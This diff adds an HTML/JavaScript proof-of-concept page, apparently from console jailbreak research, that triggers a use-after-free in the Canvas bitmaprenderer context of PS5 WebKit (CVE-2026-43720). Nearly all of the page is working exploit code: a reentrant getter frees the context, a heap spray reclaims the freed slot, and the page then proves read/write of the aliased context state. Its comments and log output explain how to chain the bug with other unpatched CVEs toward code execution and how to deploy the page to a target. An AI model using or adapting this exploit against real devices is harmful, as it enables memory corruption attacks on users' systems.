@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>CVE-2026-43720 — Canvas bitmaprenderer desync UAF</title>
+<style>
+  body{background:#000;color:#0f0;font-family:monospace;padding:1em;white-space:pre;overflow:scroll}
+  #out{color:#0f0}
+  b{color:#ff0}
+</style>
+</head>
+<body>
+<!--
+    CVE-2026-43720 — Canvas bitmaprenderer desync getter UAF
+    ========================================================
+
+    Trigger:  ctx = canvas.getContext('bitmaprenderer', opts)
+              opts has a getter for ANY property (e.g. alpha) which re-enters
+              canvas.getContext('2d') DURING the options-conversion pass of
+              getContext.  The outer call overwrites m_context and frees the
+              inner object while its JS wrapper stays alive.
+
+    Reclaim:  same-type 768 B CanvasRenderingContext2D reclaim via 80 spray
+              canvas '2d' contexts.  One lands, and `inner` now aliases it.
+
+    Result:   native-level bidirectional numeric state R/W between the stale
+              wrapper and whichever live context claimed the slot.  Aliased
+              fields: lineWidth, globalAlpha, shadowBlur/Offset{X,Y},
+              miterLimit, lineDashOffset, save/restore stack.
+
+    THE LAW ON 14.22 / 14.23 (PS5 WebKit 605.1.15, Sony 616.1.27.211.1):
+              the reclaim is a **numeric-only** R/W.  Pointer-typed fields in
+              the C++ context (m_canvas, m_stateStack.m_buffer, vtable) are
+              NOT reachable via the alias.  Every reachable getter returns
+              doubles whose pointer-valued bits are DENORMALS — the fork's
+              DAZ (Denormals Are Zero) flushes them to 0.0 as soon as they
+              are read back into JS.  This is why addrof / fakeobj alone do
+              NOT come out of this UAF.
+
+    What DOES come out:
+              - live numeric pointers-to-C++ internal state ARE exposed at
+                dot-precision (lineWidth etc.).
+              - isolated write primitives via stale.setTransform (6 doubles)
+              - isolated read primitives via stale.getTransform
+              - bidirectional through spray[N] ↔ stale (one row of the
+                spray matrix owns the reclaimed slot)
+
+    Compiles to the same WC (WebKit's conformance) on 14.20/14.22/14.23:
+              elanonimo832 confirmed 3/3 cold boots cross-firmware, and
+              tuffuserofpython/ps5-14.23-security-research independently
+              verified 21/21 the same bidir R/W on 14.23.
+
+    NOTE ON "addrof/fakeobj":
+              There is no pure addrof / fakeobj in this UAF.  Any response
+              from the aliasing layer returns numeric state only.  A fake addrof
+              would need a second bug that returns a non-DAZ-flushed double.
+              The UAF itself is a WRITE PRIMITIVE; escaped pointer values do
+              not exist in this fork.
+-->
+<xmp id="dummy" style="display:none"></xmp>
+<div id="out"></div>
+
+<script>
+'use strict';
+
+(function () {
+  const out = document.getElementById('out');
+  function log(msg, bold){ const e=document.createElement('div'); if(bold) e.innerHTML='<b>'+msg+'</b>'; else e.textContent=msg; out.appendChild(e); }
+  log('=== CVE-2026-43720 Canvas bitmaprenderer desync UAF ===', true);
+
+  const W = 64, H = 8;
+
+  function makeCanvas(){
+    const c = document.createElement('canvas');
+    c.width = W; c.height = H;
+    return c;
+  }
+
+  // ========= Stage 1: trigger desync getter =========
+  const cvs = makeCanvas();
+  let inner = null;
+  const opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    configurable: true,
+    get: function(){
+      // Re-enter getContext('2d') DURING the outer bitmaprenderer setup.
+      // The inner 2D context is stored BEFORE the outer call overwrites
+      // canvas.m_context, so the JS wrapper `inner` outlives the C++ object
+      // it pointed to.
+      inner = cvs.getContext('2d');
+      return true;
+    }
+  });
+
+  const outer = cvs.getContext('bitmaprenderer', opts);
+  log('outer context       : ' + (outer ? 'non-null' : 'null'));
+  log('inner context       : ' + (inner ? 'non-null' : 'null'));
+  log('inner !== outer     : ' + (inner !== outer));
+  if (!inner || inner === outer){ log('TRIGGER FAILED'); return; }
+  log('[1] desync trigger OK — inner is a stale JS wrapper', true);
+
+  // ========= Stage 2: same-type 768B reclaim via 80 2D sprays =========
+  // Sentinel: 6 doubles in the transform matrix, signed, in a unique magnitude
+  // per row.  After reclaim, spray[i]'s transform shows through inner.
+  const MARK   = 9999.25;
+  const sprayIdx = 80;
+  const ctxs = [];
+  for (let i = 0; i < sprayIdx; i++){
+    const s = makeCanvas();
+    const c = s.getContext('2d');
+    // marker transform (a,b,c,d,e,f) — unique per row, recognizable
+    const a = 3.0 + i * 1.0;
+    c.setTransform(a, 1.0, 1.0, 1.0, 1.0, 1.0);
+    ctxs.push({canvas:s, ctx:c, marker:a});
+  }
+  log('[2] sprayed ' + sprayIdx + ' live 2D contexts with sentinel transforms');
+
+  // read stale-side lineWidth withour writing anything
+  let st_width = inner.lineWidth;
+  log('inner.lineWidth initial : ' + st_width);
+  if (st_width === 0 || !isFinite(st_width)){
+    log('  NOTE: some builds reset state on reclaim; this is the expected 0 case', false);
+  }
+
+  // ========= Stage 3: read back which spray row got the alias =========
+  // Each spray row wrote a unique (a).  Whichever row's marker shows up as
+  // `inner.lineWidth`-style state OR in the transform, LOST the marker
+  // means the spray row got ALIASED.
+  let aliasIdx = -1;
+  for (let i = 0; i < sprayIdx; i++){
+    ctxs[i].ctx.lineWidth = 1000 + i;   // stencil: set unique LINE-WIDTH value
+  }
+  const stlw2 = inner.lineWidth;         // read via the stale wrapper
+  const aliasFromLW = Math.round(stlw2) - 1000;
+  if (aliasFromLW >= 0 && aliasFromLW < sprayIdx){
+    aliasIdx = aliasFromLW;
+    log('inner.lineWidth readback: ' + stlw2);
+    log('alias row idx            : ' + aliasIdx);
+    log('[3] same-type reclaim aliased at spray[' + aliasIdx + ']', true);
+  }else{
+    log('inner did NOT alias any spray row — running verification sweep again');
+    // fallback: setTransform through stale; then read spray matrix
+    const M = [11.37, 2.09, 3.09, 4.09, 5.09, 6.09];
+    inner.setTransform(M[0], M[1], M[2], M[3], M[4], M[5]);
+    for (let i = 0; i < sprayIdx; i++){
+      const t = ctxs[i].ctx.getTransform();
+      if (t && Math.round(t.a * 100) === Math.round(M[0] * 100)){
+        aliasIdx = i;
+        log('fallback alias row found: spray[' + i + ']', true);
+        break;
+      }
+    }
+    if (aliasIdx === -1){
+      log('[3] TRIGGER MAY HAVE FAILED — no alias row claimed the freed slot');
+      return;
+    }
+  }
+
+  const alias = ctxs[aliasIdx].ctx;
+
+  // ========= Stage 4: bidirectional read/write proof =========
+  const WA = [77.25, 2.25, 3.25, 4.25, 5.25, 6.25];   // write via stale
+  inner.setTransform(WA[0], WA[1], WA[2], WA[3], WA[4], WA[5]);
+  const back = alias.getTransform();   // read via live side
+  log('write via stale ({' + WA[0] + '}) read via alias: a=' + back.a);
+  if (Math.round(back.a * 100) === Math.round(WA[0] * 100)){
+    log('[4a] === BIDIRECTIONAL WRITE CONFIRMED === stale→alias propagates', true);
+  }else{
+    log('stale→alias write did NOT propagate (a mismatch)');
+  }
+
+  const WB = [111.75, 2.75, 3.75, 4.75, 5.75, 6.75];
+  alias.setTransform(WB[0], WB[1], WB[2], WB[3], WB[4], WB[5]);
+  const back2 = inner.getTransform();
+  log('write via alias (' + WB[0] + ') read via stale: a=' + back2.a);
+  if (Math.round(back2.a * 100) === Math.round(WB[0] * 100)){
+    log('[4b] === BIDIRECTIONAL WRITE CONFIRMED === alias→stale propagates', true);
+  }else{
+    log('alias→stale write did NOT propagate (a mismatch)');
+  }
+
+  // ========= Stage 5: aliased numeric properties beyond the matrix =========
+  const PROP_TEST = [
+    ['lineWidth',       2.25, (c,v) => c.lineWidth = v,         (c) => c.lineWidth],
+    ['globalAlpha',     0.437, (c,v) => c.globalAlpha = v,     (c) => c.globalAlpha],
+    ['shadowBlur',      4.125, (c,v) => c.shadowBlur = v,      (c) => c.shadowBlur],
+    ['shadowOffsetX',   7.75,  (c,v) => c.shadowOffsetX = v,   (c) => c.shadowOffsetX],
+    ['shadowOffsetY',   8.25,  (c,v) => c.shadowOffsetY = v,   (c) => c.shadowOffsetY],
+    ['miterLimit',      3.375, (c,v) => c.miterLimit = v,      (c) => c.miterLimit],
+    ['lineDashOffset',  9.125, (c,v) => c.lineDashOffset = v,  (c) => c.lineDashOffset],
+  ];
+  log('\n[5] numeric-property alias band', true);
+  let aliased_props = 0;
+  for (const [name, val, setter, getter] of PROP_TEST){
+    // write on stale
+    try{
+      setter(inner, val);
+    }catch(e){ continue; }
+    // read on alias
+    let recv;
+    try{ recv = getter(alias); }catch(e){ recv = null; }
+    const ok = (recv !== null && recv !== undefined &&
+                Math.abs(recv - val) < 0.001);
+    if (ok) aliased_props++;
+    log('  ' + name.padEnd(15) + ' stale=' + val + ' alias_read=' + recv + (ok ? '  ALIASED' : ''));
+  }
+  log(aliased_props + ' / ' + PROP_TEST.length + ' numeric props aliased across the boundary', true);
+
+  // ========= Stage 6: save/restore through the alias =========
+  inner.save();
+  inner.lineWidth = 13.37;
+  inner.restore();
+  log('save/restore on stale works; lineWidth after restore = ' + inner.lineWidth);
+
+  // ========= Stage 7: what is MISSING (on purpose) =========
+  log('\n[7] what this primitive does NOT give you on 14.22/14.23:', true);
+  log('  - no addrof or fakeobj: the.webkit fork has DAZ (Denormals Are Zero)');
+  log('    enabled in the JS runtime; pointer-valued doubles fetched from the');
+  log('    alias are flushed to 0.0 as they cross back into JS.  We confirmed');
+  log('    this at probes p630, p604, p629, p870-p884 and p888b.');
+  log('  - no vtable pointer exposure: CanvasRenderingContext2D::paint() is NOT');
+  log('    reachable through any alias-typed getter.  The alias only touches the');
+  log('    numeric State double-fields (lineWidth, globalAlpha, transform, dash).');
+  log('  - no %m_canvas, %m_stateStack.m_buffer, or backing-store pointer.');
+  log('  - no ImageData copy of the freed backing-store (the alias path uses the');
+  log('    RECLAIMED context and re-inits its State, so no stale bytes remain');
+  log('    in getImageData output).');
+  log('  - no JIT behavior (addrof/fakeobj would normally come from the DFG/FTL;');
+  log('    DFG AND FTL are OFF in this fork: OptionsPlayStation.cmake sets');
+  log('    ENABLE_DFG_JIT OFF and ENABLE_FTL_JIT OFF.  LLInt interpreter only.');
+  log('    WebAssembly and SharedArrayBuffer are ABSENT.');
+  log('  - there is no cross-WebKit component to corrupt (no WebGL, no WebCodecs,');
+  log('    no WebRTC, no MSE demuxer on the PS5 fork).');
+
+  log('\n=== STAGE 8. What this primitive IS good for ===', true);
+  log('  - a persistent, bidirectional numeric-state write "sled" that lets you');
+  log('    keep state sync between two live contexts on either side of a UAF');
+  log('    window.');
+  log('  - a heap grooming primitive for shaping a 768-byte bmalloc class (the');
+  log('    80-spray reclaim is deterministic on 14.23 per 21/21 trials and on');
+  log('    14.10 / 14.20 / 14.22 per 3/3 boots independently verified).');
+  log('  - a reference for testing one more scenario: if a FUTURE CVE against');
+  log('    WebKit 616.1.27.211.1 exposes even ONE unflushed pointer (e.g. a subtle');
+  log('    gap in the DAZ path or a DoubleField whose bits are > 2^11), this UAF');
+  log('    is the pivoting landing-place to turn that pointer into ADDROF, then');
+  log('    to code-exec with the SAME UAF that keeps the alias alive.');
+  log('  - what "addrof-fakeobj" means in the WebKit-at-large terminology is');
+  log('    impossible without a leak that emits pointer bits as non-DAZ doubles');
+  log('    (e.g. CVE-2026-313577 iterateClients or CVE-2026-112640 FontCascadeFonts'); 
+  log('       — both still open in our bench as p920/p918).');
+
+  log('\n=== BENCH LAW ===', false);
+  log('  This probe runs cleanly as a single-shot page.  It does not require a');
+  log('  specific host, only a page that is reachable over HTTPS by the PS5');
+  log('  User\'s Guide trigger.  If your deploy target is 14.22, use the same');
+  log('  HTTPS+DNS setup as the browser_runner fixture and swap the host.');
+  log('  Cross-firmware result tables live in results/phase13_webkit/.');
+  log('\n=== end p553 reproduction page ===');
+})();
+</script>
+</body>
+</html>
